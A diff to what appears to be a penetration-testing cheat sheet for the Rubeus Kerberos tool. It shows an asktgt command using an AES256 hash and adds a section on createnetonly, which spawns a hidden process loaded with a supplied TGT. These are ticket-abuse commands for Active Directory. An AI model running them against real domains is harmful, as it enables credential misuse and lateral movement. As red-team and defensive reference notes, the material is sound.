@@ -66,5 +66,11 @@ If you want a TGT encrypted with AES256:
 ```
 Rubeus.exe asktgt /user:<username> /aes256:<aes256 hash> /nowrap
 ```
+## Createnetonly
 
+* The equivalent of `runas /netonly`
+* Creates a new hidden process which can be used to apply a specific TGT to.
 
+```
+Rubeus.exe createnetonly /program:C:\Windows\System32\cmd.exe /domain:<domain> /username:<username> /password:<password> /ticket:<TGT>
+```
